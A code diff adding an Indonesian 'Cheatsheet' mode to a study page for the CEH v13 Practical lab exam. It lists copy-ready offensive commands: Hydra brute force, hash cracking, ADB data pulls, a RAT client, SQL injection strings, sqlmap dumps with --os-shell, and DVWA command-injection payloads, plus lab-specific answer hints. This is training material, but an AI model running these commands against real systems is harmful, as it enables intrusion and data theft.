@@ -90,6 +90,36 @@
   .dot{display:inline-block;width:9px;height:9px;border-radius:50%;margin-right:5px;vertical-align:middle}
   .dot.pasti{background:var(--ok)} .dot.verifikasi{background:var(--warn)} .dot.live{background:var(--stlive)}
   footer{color:var(--muted);font-size:11.5px;text-align:center;margin-top:24px}
+  /* mode switcher + cheatsheet */
+  .modebar{display:flex;gap:5px;margin:12px 0 2px;background:var(--panel2);padding:4px;border-radius:12px;border:1px solid var(--line)}
+  .mtab{flex:1;border:0;background:transparent;color:var(--muted);font-size:13.5px;font-weight:600;padding:9px 10px;border-radius:9px;cursor:pointer;display:flex;align-items:center;justify-content:center;gap:6px}
+  .mtab.active{background:var(--panel);color:var(--txt);box-shadow:var(--card-shadow)}
+  .mtab:not(.active):hover{color:var(--txt)}
+  #sheet{margin-top:4px}
+  .toc{display:flex;flex-wrap:wrap;gap:6px;margin:10px 0 16px}
+  .toc a{font-size:12px;color:var(--muted);text-decoration:none;border:1px solid var(--line);background:var(--panel);border-radius:999px;padding:5px 11px}
+  .toc a:hover{border-color:var(--accent);color:var(--accent)}
+  .sec{background:var(--panel);border:1px solid var(--line);border-radius:14px;padding:14px 16px 16px;margin:0 0 14px;box-shadow:var(--card-shadow);scroll-margin-top:16px}
+  .sec>h2{font-size:16px;margin:0 0 8px;display:flex;align-items:center;gap:9px;font-weight:800}
+  .sec>h2 .nx{flex:0 0 auto;width:24px;height:24px;border-radius:7px;display:grid;place-items:center;font-size:12px;color:#fff;background:linear-gradient(135deg,var(--accent),var(--accent2))}
+  .sec h3{font-size:12.5px;margin:14px 0 6px;color:var(--accent);text-transform:uppercase;letter-spacing:.4px}
+  .sec h3:first-of-type{margin-top:6px}
+  .sec p{margin:7px 0;font-size:13.5px}
+  .sec ul,.sec ol{margin:7px 0;padding-left:20px;font-size:13.5px}
+  .sec li{margin:4px 0}
+  .legendline{color:var(--muted);font-size:12px;margin:6px 0 2px}
+  .tbl{overflow-x:auto;margin:9px 0;border-radius:9px;border:1px solid var(--line)}
+  #sheet table{border-collapse:collapse;width:100%;font-size:12.6px}
+  #sheet th,#sheet td{border-bottom:1px solid var(--line);border-right:1px solid var(--line);padding:7px 10px;text-align:left;vertical-align:top}
+  #sheet tr:last-child td{border-bottom:0}
+  #sheet th:last-child,#sheet td:last-child{border-right:0}
+  #sheet th{background:var(--panel2);font-weight:700;white-space:nowrap}
+  #sheet code{background:var(--panel2);border:1px solid var(--line);border-radius:5px;padding:1px 5px;font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;font-size:12px}
+  .tip{display:flex;gap:9px;background:var(--lookbg);border:1px solid var(--lookborder);border-left:3px solid var(--look);border-radius:9px;padding:9px 11px;margin:9px 0 2px;font-size:13px}
+  .tip .licon{flex:0 0 auto}
+  .tip b{color:var(--look)}
+  .sheetintro{color:var(--muted);font-size:13px;line-height:1.6;background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:12px 14px;margin:2px 0 4px}
+  .sheetintro b{color:var(--txt)}
 </style>
 </head>
 <body>
@@ -106,12 +136,16 @@
       <a class="author" href="https://github.com/azkakasyfiz" target="_blank" rel="noopener" title="Dibuat oleh azkakz"><span class="av">A</span>by <b>azkakz</b></a>
       <button class="tbtn" id="theme" title="Ganti tema">☾ Dark</button>
     </div>
+    <div class="modebar" id="modebar">
+      <button class="mtab active" data-mode="book"><span>📘</span> Open Book</button>
+      <button class="mtab" data-mode="sheet"><span>📑</span> Cheatsheet</button>
+    </div>
     <div class="searchrow">
       <span class="ico">⌕</span>
       <input id="q" type="text" placeholder="Cari kata kunci / tempel kalimat soal: 'Identify the IP address of a Linux-based machine with port 22' …" autocomplete="off" autofocus>
       <button class="clr" id="clr" title="Hapus">✕</button>
     </div>
-    <div class="controls">
+    <div class="controls book-only">
       <div class="chips" id="chips">
         <span class="chip active" data-p="all">Semua</span>
         <span class="chip" data-p="I">Part I</span>
@@ -121,13 +155,278 @@
       </div>
       <span class="count" id="count"></span>
     </div>
-    <div class="legend">
+    <div class="legend book-only">
       <span><span class="dot pasti"></span><b>pasti</b> — jawaban sudah fix</span>
       <span><span class="dot verifikasi"></span><b>verifikasi</b> — kemungkinan besar, cek dulu</span>
       <span><span class="dot live"></span><b>scan live</b> — dibaca saat dijalankan</span>
     </div>
   </header>
   <div id="list"></div>
+  <div id="sheet" style="display:none">
+    <div class="sheetintro"><b>Cheatsheet materi CEH v13 (Practical).</b> Command siap tempel per topik — scanning, brute force, hash cracking, remote access, stego, kripto, malware analysis, Wireshark, wireless & web. Ganti <code>&lt;TIP&gt;</code> = Target IP, <code>&lt;SUBNET&gt;</code> = subnet lab. Ketik di kotak pencarian untuk memfilter bagian.</div>
+    <div class="toc">
+      <a href="#s1">1 · Scanning</a>
+      <a href="#s2">2 · Brute Force</a>
+      <a href="#s3">3 · Hash Cracking</a>
+      <a href="#s4">4 · Remote Access</a>
+      <a href="#s5">5 · Steganography</a>
+      <a href="#s6">6 · Cryptography</a>
+      <a href="#s7">7 · Malware</a>
+      <a href="#s8">8 · Wireshark</a>
+      <a href="#s9">9 · Wireless</a>
+      <a href="#s10">10 · Web Hacking</a>
+      <a href="#s11">11 · Checklist</a>
+    </div>
+
+    <section class="sec" id="s1"><h2><span class="nx">1</span>Network Scanning &amp; Enumeration</h2>
+      <h3>Host discovery</h3>
+      <div class="cmd"><button class="cp">Copy</button><pre>nmap -sn &lt;SUBNET&gt;                      # ping sweep, cari host hidup
+nmap -sn &lt;SUBNET&gt; -oG - | grep Up      # output ringkas
+netdiscover -r &lt;SUBNET&gt;                # ARP discovery</pre></div>
+      <h3>Scan umum</h3>
+      <div class="cmd"><button class="cp">Copy</button><pre>nmap -A -T4 &lt;TIP&gt;                      # aggressive: OS, version, script, traceroute
+nmap -sV -p- -T4 &lt;TIP&gt;                 # semua port + versi service
+nmap -sC -sV -p &lt;port&gt; &lt;TIP&gt;           # default script di port tertentu
+nmap -O &lt;TIP&gt;                          # deteksi OS
+nmap --script vuln &lt;TIP&gt;               # vulnerability scan</pre></div>
+      <h3>Cari host berdasarkan port (paling sering dipakai)</h3>
+      <div class="cmd"><button class="cp">Copy</button><pre>nmap -p &lt;PORT&gt; --open -T4 &lt;SUBNET&gt;</pre></div>
+      <div class="tbl"><table><thead><tr><th>Target dicari</th><th>Port</th><th>Catatan</th></tr></thead><tbody>
+        <tr><td>Domain Controller</td><td>88, 389, 445, 3268</td><td>Lihat <code>DNS_Computer_Name</code> / <code>FQDN</code> di output <code>-A</code> (script <code>rdp-ntlm-info</code> / <code>smb-os-discovery</code> / <code>ldap</code>)</td></tr>
+        <tr><td>RDP</td><td>3389</td><td>Windows remote desktop</td></tr>
+        <tr><td>SSH / Telnet</td><td>22 / 23</td><td>Linux remote login</td></tr>
+        <tr><td>SMB</td><td>139, 445</td><td>File share Windows</td></tr>
+        <tr><td>Android (ADB)</td><td>5555</td><td>Mobile device</td></tr>
+        <tr><td>RAT Theef</td><td>9871, 6703</td><td>Target RAT</td></tr>
+        <tr><td>Mercury IMAP (XAMPP/WAMP)</td><td>143</td><td>Lihat versi di kolom VERSION <code>-sV</code></td></tr>
+        <tr><td>MariaDB / MySQL</td><td>3306 (non-standar)</td><td>Wajib <code>-p-</code>, port bisa dipindah</td></tr>
+      </tbody></table></div>
+      <h3>Enumerasi DC / domain</h3>
+      <div class="cmd"><button class="cp">Copy</button><pre>nmap -A -T4 -p 389,445,3389 &lt;TIP&gt;                 # ambil DNS_Computer_Name
+nmap --script smb-os-discovery -p445 &lt;TIP&gt;
+nmap --script rdp-ntlm-info -p3389 &lt;TIP&gt;</pre></div>
+      <div class="tip"><span class="licon">💡</span><span><b>Tips:</b> service di port non-standar hanya ketemu kalau scan <code>-p-</code>. Jangan percaya default port.</span></div>
+    </section>
+
+    <section class="sec" id="s2"><h2><span class="nx">2</span>Password Cracking / Brute Force (Online)</h2>
+      <h3>Hydra — format umum</h3>
+      <div class="cmd"><button class="cp">Copy</button><pre>hydra -l &lt;user&gt; -P &lt;wordlist&gt; &lt;proto&gt;://&lt;TIP&gt; -f -V
+hydra -L users.txt -P passwords.txt &lt;proto&gt;://&lt;TIP&gt; -f</pre></div>
+      <p class="legendline"><code>-f</code> = stop saat ketemu · <code>-V</code> = verbose · <code>-t 4</code> = thread (RDP sebaiknya kecil)</p>
+      <div class="tbl"><table><thead><tr><th>Service</th><th>Perintah</th></tr></thead><tbody>
+        <tr><td>RDP</td><td><code>hydra -l Jones -P passwords.txt rdp://&lt;TIP&gt; -f</code></td></tr>
+        <tr><td>SSH</td><td><code>hydra -L users.txt -P passwords.txt ssh://&lt;TIP&gt; -f</code></td></tr>
+        <tr><td>Telnet</td><td><code>hydra -L users.txt -P passwords.txt telnet://&lt;TIP&gt; -f</code></td></tr>
+        <tr><td>SMB</td><td><code>hydra -L users.txt -P passwords.txt smb://&lt;TIP&gt; -f</code></td></tr>
+        <tr><td>FTP</td><td><code>hydra -L users.txt -P passwords.txt ftp://&lt;TIP&gt; -f</code></td></tr>
+      </tbody></table></div>
+      <div class="tip"><span class="licon">💡</span><span><b>Tips:</b> username bisa case-sensitive → coba <code>Jones</code> <b>dan</b> <code>jones</code>. Wordlist umum: <code>/usr/share/wordlists/rockyou.txt</code>.</span></div>
+      <h3>Alternatif SMB</h3>
+      <div class="cmd"><button class="cp">Copy</button><pre>nmap --script smb-brute -p445 &lt;TIP&gt;
+crackmapexec smb &lt;TIP&gt; -u users.txt -p passwords.txt</pre></div>
+    </section>
+
+    <section class="sec" id="s3"><h2><span class="nx">3</span>Offline Hash Cracking</h2>
+      <h3>Identifikasi hash</h3>
+      <div class="cmd"><button class="cp">Copy</button><pre>hash-identifier            # interaktif
+hashid '&lt;hash&gt;'</pre></div>
+      <div class="tbl"><table><thead><tr><th>Panjang hex</th><th>Kemungkinan</th></tr></thead><tbody>
+        <tr><td>32</td><td>MD5 / NTLM</td></tr>
+        <tr><td>40</td><td>SHA1</td></tr>
+        <tr><td>56</td><td>SHA224</td></tr>
+        <tr><td>64</td><td>SHA256</td></tr>
+        <tr><td>128</td><td>SHA512</td></tr>
+      </tbody></table></div>
+      <h3>John / Hashcat</h3>
+      <div class="cmd"><button class="cp">Copy</button><pre>john --format=raw-md5 --wordlist=rockyou.txt hash.txt
+john --show hash.txt
+
+hashcat -m 0    hash.txt rockyou.txt     # MD5
+hashcat -m 100  hash.txt rockyou.txt     # SHA1
+hashcat -m 1400 hash.txt rockyou.txt     # SHA256
+hashcat -m 1000 hash.txt rockyou.txt     # NTLM</pre></div>
+      <p>Alternatif cepat: <b>crackstation.net</b> / <b>hashes.com</b> (kalau ada akses internet).</p>
+    </section>
+
+    <section class="sec" id="s4"><h2><span class="nx">4</span>Remote Access &amp; Lateral Movement</h2>
+      <h3>RDP</h3>
+      <div class="cmd"><button class="cp">Copy</button><pre>xfreerdp /u:&lt;user&gt; /p:'&lt;pass&gt;' /v:&lt;TIP&gt; +clipboard /cert:ignore
+rdesktop &lt;TIP&gt;</pre></div>
+      <p>Dari Windows: <code>mstsc</code> → masukkan IP.</p>
+      <h3>SSH / Telnet (Linux target)</h3>
+      <div class="cmd"><button class="cp">Copy</button><pre>ssh &lt;user&gt;@&lt;TIP&gt;
+telnet &lt;TIP&gt;
+# setelah masuk:
+find / -name "StealthNet.txt" 2&gt;/dev/null
+cat /path/to/file</pre></div>
+      <h3>SMB</h3>
+      <div class="cmd"><button class="cp">Copy</button><pre>smbclient -L //&lt;TIP&gt; -U &lt;user&gt;              # list share
+smbclient //&lt;TIP&gt;/&lt;share&gt; -U &lt;user&gt;         # masuk share
+smb: \&gt; ls
+smb: \&gt; get QuantumCoder.txt</pre></div>
+      <p>Dari Windows Explorer: <code>\\&lt;TIP&gt;\</code> → login user/pass.</p>
+      <h3>ADB (Android, port 5555)</h3>
+      <div class="cmd"><button class="cp">Copy</button><pre>adb connect &lt;TIP&gt;:5555
+adb devices
+adb shell                                    # shell interaktif
+adb pull /sdcard/ ./sdcard_dump              # tarik semua isi sdcard
+tree sdcard_dump | less                      # cari file (mis. .bmp)
+find sdcard_dump -iname "*.bmp"</pre></div>
+      <h3>RAT — Theef (Windows)</h3>
+      <ol>
+        <li>Cari target: <code>nmap -p 9871,6703 --open &lt;SUBNET&gt;</code></li>
+        <li>Jalankan <code>Client210.exe</code> (folder Theef) → masukkan IP target → Connect.</li>
+        <li>File Manager → navigasi via GUI sampai folder user.</li>
+        <li>Kalau GUI mentok, <b>ketik path manual</b> di address bar, mis. <code>C:\Users\Martin\...\Honeywell</code>.</li>
+        <li>Hitung jumlah file.</li>
+      </ol>
+    </section>
+
+    <section class="sec" id="s5"><h2><span class="nx">5</span>Steganography</h2>
+      <div class="tbl"><table><thead><tr><th>Jenis file / clue</th><th>Tool</th></tr></thead><tbody>
+        <tr><td><code>.txt</code> whitespace tersembunyi + key</td><td><b>SNOW</b></td></tr>
+        <tr><td><code>.bmp</code>, <code>.png</code> (Windows GUI)</td><td><b>OpenStego</b>, <b>QuickStego</b></td></tr>
+        <tr><td><code>.jpg</code>, <code>.bmp</code>, <code>.wav</code> (Linux)</td><td><b>steghide</b></td></tr>
+        <tr><td>Gambar apa pun — cek cepat</td><td><code>strings</code>, <code>exiftool</code>, <code>zsteg</code>, <code>binwalk</code></td></tr>
+      </tbody></table></div>
+      <div class="cmd"><button class="cp">Copy</button><pre># SNOW (Windows: SNOW.EXE)
+snow -C -p "password" pixelpioneer.txt
+
+# steghide
+steghide info image.bmp
+steghide extract -sf image.bmp              # Enter kalau tanpa passphrase
+steghide extract -sf image.bmp -p &lt;pass&gt;
+
+# quick checks
+strings image.bmp | tail
+exiftool image.bmp
+zsteg image.bmp
+binwalk -e image.bmp</pre></div>
+      <div class="tip"><span class="licon">💡</span><span>Clue <b>"left open / unguarded"</b> = biasanya <b>tanpa password</b> (kosongkan passphrase).</span></div>
+    </section>
+
+    <section class="sec" id="s6"><h2><span class="nx">6</span>Cryptography, Encoding &amp; Encrypted Containers</h2>
+      <h3>CryptoForge (.cfe)</h3>
+      <p>Windows → klik kanan file <code>.cfe</code> → <b>Decrypt</b> → masukkan password (hint dari soal, mis. password hasil crack RDP).</p>
+      <h3>VeraCrypt</h3>
+      <ol>
+        <li>Crack hash password dulu (lihat §3).</li>
+        <li>Buka <b>VeraCrypt</b> → <i>Select File</i> → pilih volume (mis. <code>C:\Mass1nfo</code>).</li>
+        <li>Pilih drive letter kosong → <b>Mount</b> → masukkan password.</li>
+        <li>Buka drive di Explorer → baca file (mis. <code>CS_eng.txt</code>).</li>
+        <li>Selesai → <b>Dismount</b>.</li>
+      </ol>
+      <h3>Base64</h3>
+      <div class="cmd"><button class="cp">Copy</button><pre>echo '&lt;string&gt;' | base64 -d
+for f in *; do echo "== $f"; base64 -d "$f"; echo; done   # decode banyak file</pre></div>
+      <p>Windows (PowerShell):</p>
+      <div class="cmd"><button class="cp">Copy</button><pre>[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String("&lt;string&gt;"))</pre></div>
+      <p>Alternatif: <b>CyberChef</b> (From Base64).</p>
+      <h3>Hash file</h3>
+      <div class="cmd"><button class="cp">Copy</button><pre>sha1sum file;  sha224sum file;  sha256sum file;  md5sum file</pre></div>
+      <div class="cmd"><button class="cp">Copy</button><pre>Get-FileHash file -Algorithm SHA1      # MD5, SHA256, SHA384, SHA512 (tanpa SHA224)
+certutil -hashfile file SHA1</pre></div>
+      <div class="tip"><span class="licon">💡</span><span>SHA224 di Windows → pakai <b>DIE</b> atau <b>HashCalc</b> (lihat §7).</span></div>
+    </section>
+
+    <section class="sec" id="s7"><h2><span class="nx">7</span>Malware Analysis (Static)</h2>
+      <div class="tbl"><table><thead><tr><th>Info dicari</th><th>Tool &amp; lokasi</th></tr></thead><tbody>
+        <tr><td>Image Version, Subsystem, Linker ver</td><td><b>PE Explorer</b> → <i>Headers Info</i> / <b>CFF Explorer</b> → <i>Optional Header</i> (<code>MajorImageVersion.MinorImageVersion</code>)</td></tr>
+        <tr><td>Hash (MD5/SHA1/SHA224/SHA256), entropy</td><td><b>Detect It Easy (DIE)</b> → <i>Advanced</i> → <b>File info</b> → pilih method</td></tr>
+        <tr><td>Tipe file, packer, compiler</td><td><b>DIE</b>, <code>file &lt;binary&gt;</code></td></tr>
+        <tr><td>Strings / IoC</td><td><code>strings</code>, <b>BinText</b></td></tr>
+        <tr><td>Import/Export</td><td><b>PE Explorer</b>, <b>Dependency Walker</b></td></tr>
+        <tr><td>ELF info (Linux)</td><td><code>file</code>, <code>readelf -h</code>, <code>sha224sum</code></td></tr>
+      </tbody></table></div>
+      <div class="cmd"><button class="cp">Copy</button><pre>file Ghostware
+sha224sum Ghostware | cut -c53-56     # 4 karakter terakhir dari 56</pre></div>
+    </section>
+
+    <section class="sec" id="s8"><h2><span class="nx">8</span>Network Traffic Analysis (Wireshark)</h2>
+      <h3>Filter penting</h3>
+      <div class="tbl"><table><thead><tr><th>Tujuan</th><th>Filter</th></tr></thead><tbody>
+        <tr><td>Traffic ke target DDoS</td><td><code>ip.dst == 172.22.10.10</code></td></tr>
+        <tr><td>SYN flood</td><td><code>tcp.flags.syn == 1 &amp;&amp; tcp.flags.ack == 0</code></td></tr>
+        <tr><td>Cari string di paket</td><td><code>frame contains "IoT Publish Message"</code></td></tr>
+        <tr><td>MQTT (IoT)</td><td><code>mqtt</code> · publish: <code>mqtt.msgtype == 3</code></td></tr>
+        <tr><td>HTTP POST (kredensial)</td><td><code>http.request.method == "POST"</code></td></tr>
+        <tr><td>Filter per host</td><td><code>ip.addr == &lt;IP&gt;</code></td></tr>
+      </tbody></table></div>
+      <h3>Menu yang sering dipakai</h3>
+      <ul>
+        <li><b>Statistics → Conversations / Endpoints (IPv4)</b> → IP penyerang dengan paket terbanyak.</li>
+        <li><b>Statistics → Protocol Hierarchy</b> → protokol dominan.</li>
+        <li><b>Edit → Find Packet</b> (Ctrl+F) → <i>String</i> + <i>Packet details</i> → cari teks.</li>
+        <li><b>Follow → TCP Stream</b> → rekonstruksi percakapan.</li>
+      </ul>
+      <h3>Identifikasi OS penyerang (TTL)</h3>
+      <div class="tbl"><table><thead><tr><th>TTL awal</th><th>OS</th></tr></thead><tbody>
+        <tr><td>~128</td><td><b>Windows</b></td></tr>
+        <tr><td>~64</td><td>Linux / Android</td></tr>
+        <tr><td>~255</td><td>Cisco / network device</td></tr>
+      </tbody></table></div>
+      <p>Filter cepat: <code>ip.ttl == 128 &amp;&amp; ip.dst == 172.22.10.10</code> → lihat Source IP.</p>
+      <div class="tip"><span class="licon">📡</span><span><b>MQTT topic:</b> paket <code>Publish Message</code> → expand <b>MQ Telemetry Transport Protocol</b> → field <b>Topic</b>.</span></div>
+    </section>
+
+    <section class="sec" id="s9"><h2><span class="nx">9</span>Wireless Cracking</h2>
+      <div class="cmd"><button class="cp">Copy</button><pre>aircrack-ng Credmapwifi.cap                              # lihat BSSID/ESSID &amp; handshake
+aircrack-ng -w /usr/share/wordlists/rockyou.txt Credmapwifi.cap
+aircrack-ng -b &lt;BSSID&gt; -w wordlist.txt Credmapwifi.cap   # kalau ada banyak AP</pre></div>
+      <div class="tip"><span class="licon">💡</span><span>Butuh WPA handshake di capture. Wordlist bisa disediakan di lab.</span></div>
+    </section>
+
+    <section class="sec" id="s10"><h2><span class="nx">10</span>Web Application Hacking</h2>
+      <h3>Recon cepat</h3>
+      <div class="cmd"><button class="cp">Copy</button><pre>whatweb http://&lt;host&gt;
+nikto -h http://&lt;host&gt;
+gobuster dir -u http://&lt;host&gt; -w /usr/share/wordlists/dirb/common.txt -x txt,php
+dirb http://&lt;host&gt;</pre></div>
+      <p>Coba akses langsung file yang disebut di soal: <code>http://training.cehorg.com/phantom.txt</code></p>
+      <h3>Parameter tampering / IDOR</h3>
+      <div class="cmd"><button class="cp">Copy</button><pre>http://www.cehorg.com/index.php?page_id=103</pre></div>
+      <p>Coba juga lewat Burp (Repeater) kalau parameter ada di POST/cookie.</p>
+      <h3>SQL Injection — manual</h3>
+      <div class="cmd"><button class="cp">Copy</button><pre>' OR 1=1 --
+admin' --
+' UNION SELECT 1,2,3 --</pre></div>
+      <h3>SQL Injection — sqlmap (dengan login)</h3>
+      <ol>
+        <li>Login (mis. <code>Sarah/abc123</code>), ambil <b>cookie</b> dari DevTools (F12 → Cookies) atau <code>document.cookie</code>.</li>
+        <li>Cari URL dengan parameter (mis. <code>viewprofile.aspx?id=1</code>).</li>
+      </ol>
+      <div class="cmd"><button class="cp">Copy</button><pre>sqlmap -u "http://&lt;host&gt;/page?id=1" --cookie="&lt;cookie&gt;" --dbs
+sqlmap -u "http://&lt;host&gt;/page?id=1" --cookie="&lt;cookie&gt;" -D &lt;db&gt; --tables
+sqlmap -u "http://&lt;host&gt;/page?id=1" --cookie="&lt;cookie&gt;" -D &lt;db&gt; -T &lt;table&gt; --columns
+sqlmap -u "http://&lt;host&gt;/page?id=1" --cookie="&lt;cookie&gt;" -D &lt;db&gt; -T &lt;table&gt; --dump
+sqlmap -u "http://&lt;host&gt;/page?id=1" --cookie="&lt;cookie&gt;" --os-shell</pre></div>
+      <p class="legendline">Flag berguna: <code>--batch</code> (auto yes), <code>--level=5 --risk=3</code>, <code>--forms</code>, <code>--crawl=2</code>. Cari kolom spesifik: <code>sqlmap ... --search -C cybersec</code></p>
+      <h3>DVWA — Command Injection (Windows host)</h3>
+      <p>Login <code>admin/password</code> → <b>DVWA Security = Low</b> → menu <b>Command Injection</b>:</p>
+      <div class="cmd"><button class="cp">Copy</button><pre>127.0.0.1 | dir C:\wamp64\www\DVWA\SecureWeb\prod\
+127.0.0.1 | type C:\wamp64\www\DVWA\SecureWeb\prod\&lt;file&gt;</pre></div>
+      <p>Lalu decode isi file (base64) → lihat §6.</p>
+      <div class="tbl"><table><thead><tr><th>Linux target</th><th>Windows target</th></tr></thead><tbody>
+        <tr><td><code>; ls -la /path</code></td><td><code>| dir C:\path</code></td></tr>
+        <tr><td><code>; cat file</code></td><td><code>| type file</code></td></tr>
+        <tr><td><code>; whoami</code></td><td><code>| whoami</code></td></tr>
+      </tbody></table></div>
+    </section>
+
+    <section class="sec" id="s11"><h2><span class="nx">11</span>Alur Kerja Cepat (Checklist)</h2>
+      <ol>
+        <li><code>nmap -sn &lt;SUBNET&gt;</code> → daftar host.</li>
+        <li><code>nmap -sV -p- -T4</code> per host (atau <code>-A</code>) → catat port &amp; service tiap IP.</li>
+        <li>Petakan: port 3389/22/23/445/5555/9871 → host mana.</li>
+        <li>Brute force service yang dibutuhkan (Hydra).</li>
+        <li>Masuk, ambil file, lalu decrypt / stego / hash sesuai jenis file.</li>
+        <li>File lokal → Wireshark / DIE / PE Explorer / VeraCrypt / aircrack.</li>
+        <li>Web → recon, parameter tampering, SQLi (sqlmap + cookie), DVWA command injection.</li>
+      </ol>
+      <div class="tip"><span class="licon">🎯</span><span><b>Selalu cek format jawaban</b> (jumlah karakter, huruf besar/kecil, posisi simbol) sebelum submit.</span></div>
+    </section>
+    <div class="empty" id="sheet-empty" style="display:none">Tidak ada bagian cheatsheet yang cocok. Coba kata kunci lain — mis. <b>nmap</b>, <b>hydra</b>, <b>steghide</b>, <b>mqtt</b>, <b>sqlmap</b>.</div>
+  </div>
   <footer>Kisi-kisi referensi untuk lab resmi CEH Engage (iLabs). Cari pakai topik, tool, IP, format jawaban, atau tempel kalimat soal aslinya. Baris 🎯 = tempat jawaban di output.<br>© 2026 azkakz · Dibuat oleh azkakz untuk keperluan belajar &amp; mengajar.</footer>
 </div>
 
@@ -209,7 +508,13 @@
   var count = document.getElementById('count');
   var chips = document.getElementById('chips');
   var themeBtn = document.getElementById('theme');
+  var modebar = document.getElementById('modebar');
+  var sheet = document.getElementById('sheet');
+  var sheetEmpty = document.getElementById('sheet-empty');
+  var bookOnly = document.querySelectorAll('.book-only');
+  var bookPH = q.getAttribute('placeholder');
   var part = 'all';
+  var mode = 'book';
 
   // ---- theme (default light; toggle + remember) ----
   function applyTheme(t){
@@ -310,8 +615,46 @@
     list.innerHTML = rows.length ? html : '<div class="empty">Tidak ada yang cocok. Coba kata kunci lain — mis. <b>nmap</b>, <b>VeraCrypt</b>, <b>MQTT</b>, <b>WASC</b>, nomor IP, atau tempel potongan kalimat soalnya.</div>';
   }
 
-  q.addEventListener('input', render);
-  clr.addEventListener('click', function(){ q.value=''; render(); q.focus(); });
+  // ---- cheatsheet filter ----
+  function filterSheet(){
+    var raw = q.value.trim().toLowerCase();
+    var terms = raw.length ? raw.split(/\s+/).filter(Boolean) : [];
+    clr.style.display = raw.length ? 'block' : 'none';
+    var secs = sheet.querySelectorAll('.sec'), shown = 0;
+    [].forEach.call(secs, function(s){
+      var ok = !terms.length || terms.every(function(t){ return s.textContent.toLowerCase().indexOf(t)!==-1; });
+      s.style.display = ok ? '' : 'none';
+      if(ok) shown++;
+    });
+    sheetEmpty.style.display = shown ? 'none' : '';
+  }
+
+  // ---- mode switcher (Open Book <-> Cheatsheet) ----
+  function applyMode(m){
+    mode = m;
+    var book = m==='book';
+    list.style.display = book ? '' : 'none';
+    sheet.style.display = book ? 'none' : '';
+    [].forEach.call(bookOnly, function(el){ el.style.display = book ? '' : 'none'; });
+    [].forEach.call(modebar.children, function(b){ b.classList.toggle('active', b.getAttribute('data-mode')===m); });
+    q.placeholder = book ? bookPH : 'Cari di cheatsheet: nmap, hydra, steghide, mqtt, sqlmap …';
+    if(book) render(); else filterSheet();
+  }
+  modebar.addEventListener('click', function(e){
+    var b = e.target.closest('.mtab'); if(!b) return;
+    applyMode(b.getAttribute('data-mode'));
+  });
+  // copy buttons inside the cheatsheet
+  sheet.addEventListener('click', function(e){
+    var btn = e.target.closest('.cp'); if(!btn) return;
+    var pre = btn.parentNode.querySelector('pre');
+    navigator.clipboard && navigator.clipboard.writeText(pre.innerText).then(function(){
+      var old = btn.textContent; btn.textContent='Tersalin'; setTimeout(function(){btn.textContent=old;},1200);
+    });
+  });
+
+  q.addEventListener('input', function(){ mode==='book' ? render() : filterSheet(); });
+  clr.addEventListener('click', function(){ q.value=''; mode==='book' ? render() : filterSheet(); q.focus(); });
   chips.addEventListener('click', function(e){
     var c = e.target.closest('.chip'); if(!c) return;
     part = c.getAttribute('data-p');
